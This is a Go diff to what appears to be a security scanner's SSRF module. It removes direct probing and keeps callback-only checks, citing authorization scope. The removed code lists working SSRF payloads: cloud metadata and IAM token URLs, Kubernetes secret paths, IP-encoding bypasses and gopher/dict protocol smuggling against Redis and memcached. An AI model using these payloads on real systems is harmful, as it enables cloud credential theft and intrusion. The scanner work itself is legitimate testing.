@@ -12,7 +12,6 @@ import (
 
 	"github.com/akha-security/akca/engine/internal/httpclient"
 	"github.com/akha-security/akca/engine/internal/payloadgen"
-	"github.com/akha-security/akca/engine/internal/verification"
 )
 
 func (r *Runner) RunGroupB(ctx context.Context, targets []ScanTarget) ([]ModuleFinding, error) {
@@ -143,141 +142,32 @@ func (r *Runner) runSSRF(ctx context.Context, target ScanTarget) []ModuleFinding
 		r.emitSkip("ssrf", target, reason)
 		return nil
 	}
-	strongCandidate, _ := ssrfReady(target)
-	var oastProbes []payloadgen.Payload
-	if r.cfg.EnableOAST {
-		if r.oast != nil {
-			oastProbes = r.buildSSRFOASTProbes(ctx, target)
-			if len(oastProbes) == 0 {
-				r.emitOnce("ssrf_oast_url_unavailable", "coverage_gap", "SSRF OAST URL generation failed", map[string]interface{}{
-					"module": "ssrf", "endpoint": target.EndpointURL, "parameter": target.Parameter,
-				})
-			}
-		} else {
-			r.emitOnce("ssrf_oast_listener_unavailable", "coverage_gap", "SSRF blind OAST coverage unavailable because listener is not running", map[string]interface{}{
-				"module": "ssrf", "endpoint": target.EndpointURL, "parameter": target.Parameter,
-			})
-		}
-	}
-	_ = r.emit("ssrf_probe_started", "SSRF probe coverage started", map[string]interface{}{
-		"scan_id": r.scanID, "endpoint": target.EndpointURL, "parameter": target.Parameter,
-		"mode":         map[bool]string{true: "direct_and_oast", false: "oast_only"}[strongCandidate],
-		"oast_enabled": r.cfg.EnableOAST, "oast_registered": len(oastProbes) > 0,
+	// In-scope HTTP traffic does not authorize the target to access private
+	// resources. Keep existing explicitly configured callback-only coverage.
+	r.emitOnce("ssrf_direct_disabled", "coverage_gap", "SSRF direct destination checks are disabled; no direct evidence will be claimed", map[string]interface{}{
+		"module": "ssrf",
 	})
-	oastSent := r.sendSSRFOASTProbes(ctx, target, oastProbes)
-	if !strongCandidate {
-		// Always attempt OAST probes for weak candidates when available.
-		if oastSent > 0 {
-			_ = r.emit("ssrf_oast_probe_coverage", "SSRF OAST probe coverage recorded", map[string]interface{}{
-				"scan_id": r.scanID, "endpoint": target.EndpointURL, "parameter": target.Parameter,
-				"probes_sent": oastSent, "candidate_strength": "weak",
-			})
-		}
-		// Also try a lightweight direct response-based check against cloud
-		// metadata endpoints. This ensures weak candidates are not entirely
-		// dependent on OAST for detection.
-		if directFindings := r.ssrfDirectResponseCheck(ctx, target); len(directFindings) > 0 {
-			return directFindings
-		}
-		if len(oastProbes) == 0 {
-			r.emitSkip("ssrf", target, "weak SSRF candidate: OAST unavailable and direct metadata check negative")
-		}
+	if !r.cfg.EnableOAST || r.oast == nil {
+		r.emitSkip("ssrf", target, "callback-only SSRF assessment unavailable")
 		return nil
 	}
-	baseline, ok, baselineReason := r.stableNativeBaselineForModule(ctx, "ssrf", target)
-	if !ok {
-		r.emitSkip("ssrf", target, baselineReason)
+	probes := r.buildSSRFOASTProbes(ctx, target)
+	if len(probes) == 0 {
+		r.emitSkip("ssrf", target, "callback registration unavailable")
 		return nil
 	}
-	type directObservation struct {
-		payload payloadgen.Payload
-		rr      httpclient.RequestResponse
-	}
-	observations := map[string][]directObservation{}
-	var out []ModuleFinding
-	for _, p := range r.modulePayloads(target, "ssrf", "") {
-		if p.ExpectedSignal == "blind_oast" {
-			continue
-		}
-		rr, err := r.probeSSRF(ctx, target, p)
-		if err != nil {
-			continue
-		}
-		if runtimeFinding, handled := r.runtimeSinkProof(ctx, "ssrf", target, p, baseline, rr); handled {
-			if runtimeFinding != nil {
-				r.recordFinding(ctx, &out, runtimeFinding, "ssrf", runtimeFinding.Evidence.Signal)
-				return out
-			}
-			continue
-		}
-		signal := normalizedSSRFSignal(p)
-		if !ssrfSignalConfirmed(p, baseline.Response, rr.Response, signal) {
-			continue
-		}
-		observations[signal] = append(observations[signal], directObservation{payload: p, rr: rr})
-	}
-
-	for signal, proofs := range observations {
-		if len(proofs) >= 2 {
-			// Standard two-probe confirmation
-			first := proofs[0]
-			f := r.verifyAndBuild(ctx, "ssrf", target, first.payload, baseline, first.rr, signal, false, false, "", "")
-			if f != nil {
-				f.Description += " Confirmed by two independent provider-specific direct-response probes."
-				f.Evidence.Verification.UpgradeReasons = append(f.Evidence.Verification.UpgradeReasons,
-					"two_provider_specific_probes")
-			}
-			if r.recordFinding(ctx, &out, f, "ssrf", signal) {
-				return out
-			}
-		} else if len(proofs) == 1 && ssrfHighConfidenceMetadata(
-			proofs[0].payload, baseline.Response, proofs[0].rr.Response, signal,
-		) {
-			// Single probe with very high-confidence cloud metadata fingerprint.
-			// Accept as HighConfidence (not Confirmed) since only one probe matched.
-			first := proofs[0]
-			f := r.verifyAndBuild(ctx, "ssrf", target, first.payload, baseline, first.rr, signal, false, false, "", "")
-			if f != nil {
-				f.Description += " Cloud metadata fingerprint detected in single-probe response body."
-				if f.Evidence.Verification.Confidence == verification.Confirmed {
-					f.Evidence.Verification.Confidence = verification.HighConfidence
-					if f.Evidence.Verification.Score >= 0.9 {
-						f.Evidence.Verification.Score = 0.85
-					}
-				}
-			}
-			if r.recordFinding(ctx, &out, f, "ssrf", signal) {
-				return out
-			}
-		} else if len(proofs) == 1 {
-			// Single probe without high-confidence metadata: re-probe to verify
-			// the signal is reproducible before accepting.
-			first := proofs[0]
-			reprobe, repErr := r.probeSSRF(ctx, target, first.payload)
-			if repErr == nil && ssrfSignalConfirmed(first.payload, baseline.Response, reprobe.Response, signal) {
-				f := r.verifyAndBuild(ctx, "ssrf", target, first.payload, baseline, reprobe, signal, false, false, "", "")
-				if f != nil {
-					f.Description += " Verified by single-probe re-confirmation."
-					if f.Evidence.Verification.Confidence == verification.Confirmed {
-						f.Evidence.Verification.Confidence = verification.HighConfidence
-						if f.Evidence.Verification.Score >= 0.9 {
-							f.Evidence.Verification.Score = 0.80
-						}
-					}
-				}
-				if r.recordFinding(ctx, &out, f, "ssrf", signal) {
-					return out
-				}
-			}
-		}
-	}
-	if len(oastProbes) > 0 {
-		_ = r.emit("ssrf_oast_probe_coverage", "SSRF OAST probe coverage recorded", map[string]interface{}{
-			"scan_id": r.scanID, "endpoint": target.EndpointURL, "parameter": target.Parameter,
-			"probes_sent": oastSent, "candidate_strength": "strong",
+	_ = r.emit("ssrf_probe_started", "SSRF callback-only assessment started", map[string]interface{}{
+		"scan_id": r.scanID, "endpoint": target.EndpointURL, "parameter": target.Parameter,
+		"mode": "oast_only", "oast_enabled": true, "oast_registered": true,
+	})
+	if sent := r.sendSSRFOASTProbes(ctx, target, probes); sent > 0 {
+		_ = r.emit("ssrf_oast_probe_coverage", "SSRF callback attempt recorded", map[string]interface{}{
+			"scan_id": r.scanID, "endpoint": target.EndpointURL, "parameter": target.Parameter, "probes_sent": sent,
 		})
+	} else {
+		r.emitSkip("ssrf", target, "no callback attempt accepted by the transport")
 	}
-	return out
+	return nil
 }
 
 func (r *Runner) buildSSRFOASTProbes(ctx context.Context, target ScanTarget) []payloadgen.Payload {
@@ -389,112 +279,6 @@ func ssrfHighConfidenceMetadata(p payloadgen.Payload, baseline, probe httpclient
 	default:
 		return false
 	}
-}
-
-func (r *Runner) probeSSRF(ctx context.Context, target ScanTarget, p payloadgen.Payload) (httpclient.RequestResponse, error) {
-	headers := map[string]string{}
-	switch normalizedSSRFSignal(p) {
-	case "gcp_metadata", "gcp_token":
-		headers["Metadata-Flavor"] = "Google"
-	case "azure_metadata", "azure_token":
-		headers["Metadata"] = "true"
-	}
-	if p.Variant == "aws_imds_v2_token" {
-		headers["X-aws-ec2-metadata-token-ttl-seconds"] = "21600"
-	}
-	if len(headers) > 0 {
-		return r.probeWithHeadersForModule(ctx, "ssrf", target, strings.TrimSpace(p.Value), headers)
-	}
-	return r.probeForModule(ctx, "ssrf", target, strings.TrimSpace(p.Value))
-}
-
-// ssrfDirectResponseCheck performs a lightweight direct response-based SSRF
-// check for weak candidates. It sends cloud metadata payloads and checks
-// for known metadata fingerprints in the response body, without requiring
-// OAST callbacks.
-func (r *Runner) ssrfDirectResponseCheck(ctx context.Context, target ScanTarget) []ModuleFinding {
-	baseline, ok, reason := r.stableNativeBaselineForModule(ctx, "ssrf", target)
-	if !ok {
-		r.emitSkip("ssrf", target, "weak candidate direct check: "+reason)
-		return nil
-	}
-	metadataPayloads := []payloadgen.Payload{
-		{VulnClass: "ssrf", Value: "http://169.254.169.254/latest/meta-data/", ExpectedSignal: "aws_metadata", Variant: "aws_imds_v1"},
-		{VulnClass: "ssrf", Value: "http://169.254.169.254/latest/api/token", ExpectedSignal: "aws_metadata", Variant: "aws_imds_v2_token"},
-		{VulnClass: "ssrf", Value: "http://169.254.169.254/latest/meta-data/iam/security-credentials/", ExpectedSignal: "aws_iam_role", Variant: "aws_iam_security_credentials"},
-		{VulnClass: "ssrf", Value: "http://metadata.google.internal/computeMetadata/v1/", ExpectedSignal: "gcp_metadata", Variant: "gcp_metadata"},
-		{VulnClass: "ssrf", Value: "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token", ExpectedSignal: "gcp_token", Variant: "gcp_service_account_token"},
-		{VulnClass: "ssrf", Value: "http://169.254.169.254/metadata/instance?api-version=2021-02-01", ExpectedSignal: "azure_metadata", Variant: "azure_imds"},
-		{VulnClass: "ssrf", Value: "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/", ExpectedSignal: "azure_token", Variant: "azure_identity_token"},
-		{VulnClass: "ssrf", Value: "http://127.0.0.1:2375/version", ExpectedSignal: "docker_api", Variant: "docker_daemon"},
-		{VulnClass: "ssrf", Value: "http://127.0.0.1:8500/v1/agent/self", ExpectedSignal: "consul_api", Variant: "consul_service"},
-		{VulnClass: "ssrf", Value: "http://127.0.0.1/", ExpectedSignal: "internal_ip", Variant: "loopback_ip"},
-		{VulnClass: "ssrf", Value: "http://localhost/", ExpectedSignal: "internal_ip", Variant: "loopback_localhost"},
-		// IP representation bypass variants (127.0.0.1 and 169.254.169.254)
-		{VulnClass: "ssrf", Value: "http://2130706433/", ExpectedSignal: "internal_ip", Variant: "decimal_127_0_0_1"},
-		{VulnClass: "ssrf", Value: "http://2852039166/latest/meta-data/", ExpectedSignal: "aws_metadata", Variant: "decimal_imds_ip"},
-		{VulnClass: "ssrf", Value: "http://0x7f000001/", ExpectedSignal: "internal_ip", Variant: "hex_ip"},
-		{VulnClass: "ssrf", Value: "http://0xa9fea9fe/latest/meta-data/", ExpectedSignal: "aws_metadata", Variant: "hex_imds_ip"},
-		{VulnClass: "ssrf", Value: "http://0177.0.0.1/", ExpectedSignal: "internal_ip", Variant: "octal_ip"},
-		{VulnClass: "ssrf", Value: "http://0251.0372.0251.0372/latest/meta-data/", ExpectedSignal: "aws_metadata", Variant: "octal_imds_ip"},
-		{VulnClass: "ssrf", Value: "http://[::1]/", ExpectedSignal: "internal_ip", Variant: "ipv6_loopback"},
-		{VulnClass: "ssrf", Value: "http://127.1/", ExpectedSignal: "internal_ip", Variant: "short_loopback"},
-		{VulnClass: "ssrf", Value: "http://[0:0:0:0:0:ffff:127.0.0.1]/", ExpectedSignal: "internal_ip", Variant: "ipv6_mapped_v4"},
-		{VulnClass: "ssrf", Value: "http://127.0.0.1.nip.io/", ExpectedSignal: "internal_ip", Variant: "dns_rebind_nip_io"},
-		{VulnClass: "ssrf", Value: "http://169.254.169.254.nip.io/latest/meta-data/", ExpectedSignal: "aws_metadata", Variant: "dns_rebind_imds_nip_io"},
-		// Additional cloud providers & orchestrators
-		{VulnClass: "ssrf", Value: "http://100.100.100.200/latest/meta-data/", ExpectedSignal: "alibaba_metadata", Variant: "alibaba_metadata"},
-		{VulnClass: "ssrf", Value: "http://169.254.169.254/metadata/v1.json", ExpectedSignal: "do_metadata", Variant: "digitalocean_metadata"},
-		{VulnClass: "ssrf", Value: "http://192.0.0.192/latest/meta-data/", ExpectedSignal: "oracle_metadata", Variant: "oracle_cloud_metadata"},
-		{VulnClass: "ssrf", Value: "https://kubernetes.default.svc/api/v1/namespaces/default/secrets", ExpectedSignal: "k8s_secrets", Variant: "k8s_internal_api"},
-		{VulnClass: "ssrf", Value: "file:///var/run/secrets/kubernetes.io/serviceaccount/token", ExpectedSignal: "k8s_secrets", Variant: "k8s_service_account_token"},
-		// Protocol smuggling variants
-		{VulnClass: "ssrf", Value: "gopher://127.0.0.1:6379/_PING%0d%0a", ExpectedSignal: "protocol_smuggling", Variant: "gopher_redis"},
-		{VulnClass: "ssrf", Value: "gopher://127.0.0.1:6379/_INFO%0d%0a", ExpectedSignal: "redis_service", Variant: "gopher_redis_info"},
-		{VulnClass: "ssrf", Value: "dict://127.0.0.1:11211/stat", ExpectedSignal: "protocol_smuggling", Variant: "dict_memcached"},
-		{VulnClass: "ssrf", Value: "dict://127.0.0.1:6379/info", ExpectedSignal: "redis_service", Variant: "dict_redis"},
-		{VulnClass: "ssrf", Value: "ldap://127.0.0.1:389/o=base", ExpectedSignal: "protocol_smuggling", Variant: "ldap_smuggling"},
-
-		// Additional variations
-		{VulnClass: "ssrf", Value: "http://[::ffff:169.254.169.254]/latest/meta-data/", ExpectedSignal: "aws_metadata", Variant: "ipv6_mapped_aws"},
-		{VulnClass: "ssrf", Value: "http://017700000001/", ExpectedSignal: "internal_ip", Variant: "octal_notation_long"},
-		{VulnClass: "ssrf", Value: "http://0/", ExpectedSignal: "internal_ip", Variant: "zero_ip"},
-	}
-	var out []ModuleFinding
-	for _, p := range metadataPayloads {
-		if ctx.Err() != nil {
-			break
-		}
-		rr, err := r.probeSSRF(ctx, target, p)
-		if err != nil {
-			continue
-		}
-		if ssrfHighConfidenceMetadata(p, baseline.Response, rr.Response, p.ExpectedSignal) {
-			signal := normalizedSSRFSignal(p)
-			f := r.verifyAndBuild(ctx, "ssrf", target, p, baseline, rr, signal, false, false, "", "")
-			if f != nil {
-				lowerBody := strings.ToLower(rr.Response.Body)
-				if strings.Contains(lowerBody, "accesskeyid") || strings.Contains(lowerBody, "secretaccesskey") ||
-					strings.Contains(lowerBody, "access_token") || strings.Contains(lowerBody, "security-credentials") {
-					f.Title = "Critical SSRF — Cloud IAM / Token Exposure (" + p.Variant + ")"
-					f.Severity = "critical"
-					f.Description = "Server-Side Request Forgery successfully retrieved cloud instance credentials / IAM tokens from internal metadata."
-				} else {
-					f.Description += " Direct response SSRF signal detected on target."
-				}
-				if f.Evidence.Verification.Confidence == verification.Confirmed {
-					f.Evidence.Verification.Confidence = verification.HighConfidence
-					if f.Evidence.Verification.Score >= 0.9 {
-						f.Evidence.Verification.Score = 0.85
-					}
-				}
-			}
-			if r.recordFinding(ctx, &out, f, "ssrf", signal) {
-				return out
-			}
-		}
-	}
-	return out
 }
 
 func (r *Runner) stableNativeBaseline(ctx context.Context, target ScanTarget) (httpclient.RequestResponse, bool, string) {
